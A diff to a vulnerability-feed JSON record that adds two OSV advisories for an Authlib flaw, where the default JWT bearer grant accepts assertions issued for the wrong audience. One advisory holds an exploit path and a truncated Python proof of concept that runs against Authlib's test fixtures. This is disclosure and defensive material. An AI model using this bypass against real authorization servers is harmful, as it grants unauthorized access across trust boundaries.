@@ -13,6 +13,7 @@
   "published": "2026-10-22T22:18:04.747Z",
   "modified": "2026-10-30T10:11:00.829781321Z",
   "severity": "MODERATE",
+  "severity_source": "feed (GHSA-fch4-3c6x-j4gc)",
   "cvss": "CVSS:3.1/AV:N/AC:H/PR:L/UI:N/S:U/C:H/I:H/A:N",
   "kev": false,
   "kev_date_added": null,
@@ -63,6 +64,106 @@
     "name": "OSV.dev / GitHub Advisory Database",
     "url": "https://osv.dev/vulnerability/GHSA-fch4-3c6x-j4gc",
     "license": "CC-BY-4.0"
+  },
+  "parts": {
+    "GHSA-fch4-3c6x-j4gc": {
+      "osv_id": "GHSA-fch4-3c6x-j4gc",
+      "aliases": [
+        "CVE-2026-114618",
+        "PYSEC-2026-4358"
+      ],
+      "summary": "Authlib: Default JWT bearer grant accepts assertions for the wrong audience",
+      "details": "## Description\n\n### Summary\n\nAuthlib's default RFC 7523 JWT bearer grant leaves `get_audiences()` empty, so `verify_claims()` only checks that an `aud` claim *exists* instead of requiring it to match the current authorization server's token endpoint. An attacker holding a legitimately issued JWT assertion for *any* audience can present it to a different authorization server sharing the same signing key and obtain an access token.\n\nTo be completely transparent, AI tools helped surface it. However, we have independently reproduced and carefully validated the issue. We follow responsible disclosure practices and are sharing this privately.\n\n### Affected Entrypoints\n\n- `authlib.oauth2.rfc7523.JWTBearerGrant` — default `get_audiences()` returns empty list\n- `authlib.jose.jwt.decode()` with `claims_options` for audience validation\n- `authlib.integrations.flask_oauth2.ResourceProtector.validate_request()` when audience checking is enabled\n\n### Exploit Path\n\n```\n1. Attacker authenticates to Service A (low-privilege)\n2. Authorization server issues JWT with \"aud\": \"https://evil.test/token\"\n3. Attacker presents this assertion to Service B's token endpoint\n4. Service B uses default JWTBearerGrant (get_audiences() = [])\n5. verify_claims() only checks aud *exists*, not its value\n6. Service B issues an access token — audience bypass achieved\n```\n\n### Proof of Concept\n\n```python\n#!/usr/bin/env python3\n\"\"\"\nDemonstrates that the default JWTBearerGrant accepts JWT assertions\nwhose audience does not match the token endpoint, while a strict\naudience override correctly rejects them.\n\"\"\"\nimport json\nimport os\nimport sys\n\nfrom joserfc.jwk import KeySet, OctKey\n\nWRONG_AUDIENCE = \"https://evil.test/token\"\nEXPECTED_AUDIENCE = \"https://provider.test/token\"\nGRANT_TYPE = \"urn:ietf:params:oauth:grant-type:jwt-bearer\"\n\n\ndef build_and_exercise(strict_audience: bool) -> tuple[int, dict]:\n    from authlib.oauth2.rfc7523 import JWTBearerGrant as BaseJWTBearerGrant\n    # Uses Authlib's own Flask test fixtures\n    from tests.flask.test_oauth2.models import Client, User, db\n    from tests.flask.test_oauth2.oauth2_server import (\n        create_authorization_server, create_flask_app,\n    )\n\n    class JWTBearerGrant(BaseJWTBearerGrant):\n        def resolve_issuer_client(self, issuer):\n            return Client.query.filter_by(client_id=issuer).first()\n\n        def resolve_client_public_key(self, client):\n            return KeySet([\n                OctKey.import_key(\"foo\", {\"kid\": \"1\"}),\n                OctKey.import_key(\"bar\", {\"kid\": \"2\"}),\n            ])\n\n        def authenticate_user(self, subject):\n            return None\n\n        def has_granted_permission(self, client, user):\n            return True\n\n        # Only override get_audiences when testing strict mode\n        if strict_audience:\n            def get_audiences(self):\n                return [EXPECTED_AUDIENCE]\n\n    app = create_flask_app()\n    os.environ[\"AUTHLIB_INSECURE_TRANSPORT\"] = \"true\"\n\n    with app.app_context():\n        db.init_app(app)\n        db.create_all()\n\n        user = User(username=\"demo-user\")\n        db.session.add(user)\n        db.session.commit()\n\n        client = Client(\n            user_id=user.id,\n            client_id=\"client-id\",\n            client_secret=\"client-secret\",\n        )\n        client.set_client_metadata({\n            \"scope\": \"profile\",\n            \"redirect_uris\": [\"https://client.test/authorized\"],\n            \"grant_types\": [GRANT_TYPE],\n        })\n        db.session.add(client)\n        db.session.commit()\n\n        server = create_authorization_server(app)\n        server.register_grant(JWTBearerGrant)\n\n        # Sign assertion with WRONG audience\n        assertion = JWTBearerGrant.sign(\n            \"foo\",\n            issuer=\"client-id\",\n            audience=WRONG_AUDIENCE,  # <-- Not the expected audience\n            subject=None,\n            header={\"alg\": \"HS256\", \"kid\": \"1\"},\n        )\n\n        rv = app.test_client().post(\n            \"/oauth/token\",\n        ",
+      "published": "2026-10-27T15:39:08Z",
+      "modified": "2026-10-30T10:11:00.829781321Z",
+      "severity": "MODERATE",
+      "severity_source": "feed",
+      "cvss": "CVSS:3.1/AV:N/AC:H/PR:L/UI:N/S:U/C:H/I:H/A:N",
+      "affected": [
+        {
+          "ecosystem": "PyPI",
+          "package": "authlib",
+          "layer": "auth",
+          "introduced": [],
+          "fixed": [
+            "1.9.0"
+          ],
+          "last_affected": [],
+          "purl": "pkg:pypi/authlib"
+        }
+      ],
+      "references": [
+        {
+          "type": "WEB",
+          "url": "https://github.com/authlib/authlib/security/advisories/GHSA-fch4-3c6x-j4gc"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-114618"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/authlib/authlib/pull/945"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/authlib/authlib/commit/e3bd41cb29dcfee434453b135ffb487884baeedf"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/authlib/authlib"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/authlib/authlib/releases/tag/v1.9.0"
+        }
+      ]
+    },
+    "PYSEC-2026-4358": {
+      "osv_id": "PYSEC-2026-4358",
+      "aliases": [
+        "CVE-2026-114618",
+        "GHSA-fch4-3c6x-j4gc"
+      ],
+      "summary": "",
+      "details": "Authlib is a Python library which builds OAuth and OpenID Connect servers. Prior to 1.9.0, the default RFC 7523 JWTBearerGrant.get_audiences() returns an empty list, causing JWTBearerGrant.verify_claims() to require only that an aud claim exists without matching the current authorization server. An attacker holding a legitimate assertion for another service can present it to a server that shares the signing key and uses the default grant, obtaining an access token across a trust boundary. Implementations that override get_audiences() with the server's valid audience identifiers are not affected. This issue is fixed in version 1.9.0.",
+      "published": "2026-10-22T22:18:04.747Z",
+      "modified": "2026-10-30T10:00:02.209169691Z",
+      "severity": "MODERATE",
+      "severity_source": "CVSS 3.1 vector, base score 6.8",
+      "cvss": "CVSS:3.1/AV:N/AC:H/PR:L/UI:N/S:U/C:H/I:H/A:N",
+      "affected": [
+        {
+          "ecosystem": "PyPI",
+          "package": "authlib",
+          "layer": "auth",
+          "introduced": [],
+          "fixed": [
+            "1.9.0"
+          ],
+          "last_affected": [],
+          "purl": "pkg:pypi/authlib"
+        }
+      ],
+      "references": [
+        {
+          "type": "ADVISORY",
+          "url": "https://github.com/authlib/authlib/releases/tag/v1.9.0"
+        },
+        {
+          "type": "FIX",
+          "url": "https://github.com/authlib/authlib/commit/e3bd41cb29dcfee434453b135ffb487884baeedf"
+        },
+        {
+          "type": "FIX",
+          "url": "https://github.com/authlib/authlib/pull/945"
+        },
+        {
+          "type": "EVIDENCE",
+          "url": "https://github.com/authlib/authlib/security/advisories/GHSA-fch4-3c6x-j4gc"
+        }
+      ]
+    }
   },
   "first_seen": "2026-11-29T03:44:10.216855+00:00",
   "copy": {
